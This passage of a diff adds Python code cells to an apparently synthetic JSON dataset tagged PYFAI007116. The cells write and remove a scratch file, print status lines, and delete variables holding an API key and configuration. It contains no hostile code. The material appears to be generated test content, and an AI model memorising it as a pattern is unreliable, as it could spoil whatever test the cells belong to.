indent=2)\nprint(\"PYFAI007116_S4 report written\", len(totals), \"groups\")\n",
+   "# PYFAI007116_S5 scratch file, removed afterwards\nimport os\nscratch = 'C:/pyf/ir/f/nb' + \"/scratch_PYFAI007116_S5.txt\"\nwith open(scratch, \"w\") as f:\n    f.write(\"intermediate PYFAI007116_S5 data\\n\" * 10)\nsize = os.path.getsize(scratch)\nos.remove(scratch)\nprint(\"PYFAI007116_S5 scratch size\", size, \"removed\", not os.path.exists(scratch))\n",
+   "# PYFAI007116_S6 drop sensitive values\ndel api_key, cfg\nimport gc\ngc.collect()\nprint(\"PYFAI007116_S6 cleaned\")\n"
+  ]
+ }
+}
